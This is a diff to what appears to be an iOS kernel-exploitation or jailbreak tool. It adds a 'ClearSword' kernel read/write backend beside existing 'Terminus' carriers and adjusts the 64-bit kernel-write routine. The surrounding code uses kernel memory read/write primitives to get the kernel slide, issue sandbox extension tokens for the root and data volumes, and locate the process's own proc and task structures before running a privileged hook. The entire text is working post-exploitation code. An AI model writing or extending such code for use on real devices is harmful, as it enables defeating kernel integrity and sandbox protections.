@@ -37,13 +37,20 @@ int fc_kread(uint64_t address, void *out, uint32_t size) {
 }
 static int kptr(uint64_t p) { uint64_t u = p | 0x0f00000000000000ull; return u >= 0xfffffe0000000000ull && u < 0xfffffffffffff000ull; }
 
+// Terminus writes use its exact-word carriers. ClearSword preserves adjacent
+// bytes with a 32-byte read/modify/write, which is not an atomic word store.
 int fc_kwrite64(const char *what, uint64_t address, uint64_t value, int live) {
     uint64_t old = 0, now = 0;
     if ((address & 7) || fc_kread(address, &old, 8)) { L(@"[K] %s: cannot read 0x%llx", what, address); return -1; }
     if (old == value) return 0;
     for (int attempt = 0; attempt < 3; attempt++) {
         // socket carrier: one direct eight-byte copy
-        int s = gSocket ? krw_kwritebuf(address, &value, 8) : !value ? krw_kzero64(address) : value > old ? krw_kmax64(address, value) : krw_kwrite64_exact(address, value);
+        int s = krw_active_backend() == KRWBackendClearSword ?
+            krw_kwritebuf(address, &value, 8) :
+            gSocket ? krw_kwritebuf(address, &value, 8) :
+            !value ? krw_kzero64(address) :
+            value > old ? krw_kmax64(address, value) :
+            krw_kwrite64_exact(address, value);
         if (s != KRWStatusOK) { L(@"[K] %s: store at 0x%llx failed: %@", what, address, krw_last_error()); return -1; }
         if (live) return 0;
         // a store can become visible a little after the call returns
@@ -100,7 +107,9 @@ int kernel_run(void (*hook)(void)) {
         if (task != UIBackgroundTaskInvalid) [app endBackgroundTask:task];
         return -1; }
     gInfo = krw_info(); gSocket = krw_ext_socket_carrier();
-    L(@"[K] %.1f s: kernel read/write ready (slide 0x%llx, %s carrier)", CFAbsoluteTimeGetCurrent() - t0, gInfo.kernelSlide, gSocket ? "socket" : "ANE");
+    L(@"[K] %.1f s: kernel read/write ready (slide 0x%llx, %s)", CFAbsoluteTimeGetCurrent() - t0, gInfo.kernelSlide,
+        krw_active_backend() == KRWBackendClearSword ? "ClearSword" : gSocket ? "Terminus socket" : "Terminus ANE");
+    if (krw_active_backend() == KRWBackendClearSword) L(@"[K] ClearSword writes through 32-byte read/modify/write windows");
     do {
         if (!krw_process_layout(&gLayout)) { L(@"[K] RESULT: no process layout for this kernel (%@)", krw_ext_last_error()); break; }
         NSString *why = nil; NSDictionary<NSString *, NSString *> *tokens = krw_sandbox_issue_tokens(@[@"/private/var", @"/"], logger, &why);
@@ -108,16 +117,20 @@ int kernel_run(void (*hook)(void)) {
         if (!used) { L(@"[K] RESULT: no sandbox extension for the data volume (%@)", why); break; }
         L(@"[K] %.1f s: read-write sandbox extensions: %d", CFAbsoluteTimeGetCurrent() - t0, used);
         // ANE carrier: a bulk session makes reads 16-byte copies. The socket carrier reads directly.
-        if (!gSocket) { if (krw_kread_bulk_session_begin() != KRWStatusOK) { L(@"[K] RESULT: fast kernel reads are not available on this device (%@)", krw_last_error()); break; } gBulk = 1; }
+        if (krw_active_backend() == KRWBackendTerminus && !gSocket) { if (krw_kread_bulk_session_begin() != KRWStatusOK) { L(@"[K] RESULT: fast kernel reads are not available on this device (%@)", krw_last_error()); break; } gBulk = 1; }
         uint64_t ro = 0, back = 0, task = 0;
-        gProc = find_proc();
+        gProc = krw_current_proc();
+        if (!gProc) gProc = find_proc();
         if (!gProc || fc_kread(gProc + gLayout.procROOffset, &ro, 8) || fc_kread(fc_strip(ro), &back, 8) || fc_kread(fc_strip(ro) + 8, &task, 8) ||
-            ((fc_strip(back) ^ gProc) & 0x00ffffffffffffffull) || !kptr(fc_strip(task))) { L(@"[K] RESULT: own proc / task not found (proc 0x%llx ro 0x%llx task 0x%llx)", gProc, ro, task); }
+            ((fc_strip(back) ^ gProc) & 0x00ffffffffffffffull) || !kptr(fc_strip(task)) ||
+            (krw_active_backend() == KRWBackendClearSword &&
+                krw_current_task() != fc_strip(task))) { L(@"[K] RESULT: own proc / task not found (proc 0x%llx ro 0x%llx task 0x%llx)", gProc, ro, task); }
         else { gTask = fc_strip(task); L(@"[K] %.1f s: proc 0x%llx task 0x%llx", CFAbsoluteTimeGetCurrent() - t0, gProc, gTask); hook(); rc = 0; }
     } while (0);
     if (gBulk) { krw_kread_bulk_session_end(); gBulk = 0; }
     int closed = krw_deinit();
-    L(@"[K] %.1f s: kernel session closed (%d)", CFAbsoluteTimeGetCurrent() - t0, closed);
+    L(@"[K] %.1f s: kernel session %@ (%d)", CFAbsoluteTimeGetCurrent() - t0,
+        krw_active_backend() == KRWBackendClearSword ? @"remains active" : @"closed", closed);
     if (task != UIBackgroundTaskInvalid) [app endBackgroundTask:task];
     return rc;
 }
